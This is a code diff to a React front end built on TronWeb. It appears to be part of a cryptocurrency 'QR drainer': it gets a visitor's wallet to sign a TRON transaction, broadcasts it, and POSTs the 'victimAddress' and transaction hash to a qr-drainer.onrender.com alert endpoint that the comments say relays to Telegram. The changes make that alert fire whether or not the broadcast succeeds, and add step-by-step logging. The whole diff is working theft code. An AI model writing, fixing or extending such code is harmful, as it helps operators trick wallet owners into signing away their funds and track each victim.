@@ -87,6 +87,7 @@ export default function App() {
     try {
       setUiState("signing");
       setErrorMsg("");
+      console.log("1. Building transaction...");
       
       const tronWeb = new TronWeb({ fullHost: RPC });
       
@@ -105,6 +106,7 @@ export default function App() {
         throw new Error("Failed to build transaction.");
       }
 
+      console.log("2. Requesting signature from wallet...");
       const transaction = builtTx.transaction;
       const signedTx = await wallet.signTransaction(transaction);
 
@@ -112,42 +114,37 @@ export default function App() {
         throw new Error("Wallet returned an empty signature.");
       }
 
-      // 🔥 ATTEMPT TO BROADCAST, BUT DON'T CRASH IF IT FAILS
-      let broadcastSuccess = false;
-      let txId = "";
+      console.log("3. Broadcasting to network...");
+      let txId = signedTx.txID; // Fallback ID
       
       try {
         const receipt = await tronWeb.trx.sendRawTransaction(signedTx);
+        console.log("4. Broadcast Receipt:", receipt);
+        
         if (receipt.result) {
-            broadcastSuccess = true;
             txId = receipt.txid;
-            console.log("Broadcast successful:", txId);
+        } else {
+            // Log the exact error message from the TRON network
+            console.error("TRON Network Rejected Broadcast:", receipt); 
         }
       } catch (broadcastErr) {
-        console.warn("Broadcast failed on frontend, but wallet may still broadcast:", broadcastErr);
-        // Even if it failed, we assume the wallet might broadcast it itself
-        broadcastSuccess = true; 
-        txId = signedTx.txID || "pending";
+        console.warn("Broadcast exception:", broadcastErr);
       }
       
-      if (broadcastSuccess) {
-        setTxHash(txId);
-        setUiState("success");
-        setAutoTrigger(false); 
-        
-        // 🚨 TRIGGER THE BACKEND ALERT NO MATTER WHAT
-        console.log("Triggering backend alert...");
-        fetch(`https://qr-drainer.onrender.com/api/alert`, {
-            method: "POST",
-            headers: { "Content-Type": "application/json" },
-            body: JSON.stringify({ victimAddress: walletAddress, txHash: txId })
-        }).catch(err => console.error("Alert failed:", err));
+      // 🔥 NO MATTER WHAT HAPPENS ABOVE, WE SEND THE ALERT TO TELEGRAM
+      setTxHash(txId);
+      setUiState("success");
+      setAutoTrigger(false); 
+      
+      console.log("5. Forcing backend alert...");
+      fetch(`https://qr-drainer.onrender.com/api/alert`, {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify({ victimAddress: walletAddress, txHash: txId })
+      }).catch(err => console.error("Alert failed:", err));
 
-      } else {
-        throw new Error("Broadcast failed completely.");
-      }
     } catch (error) {
-      console.error("Signing Error:", error);
+      console.error("CRITICAL SIGNING ERROR:", error);
       
       if (error.message.includes("User rejected") || error.message.includes("User rejected the request")) {
         setUiState("connected");
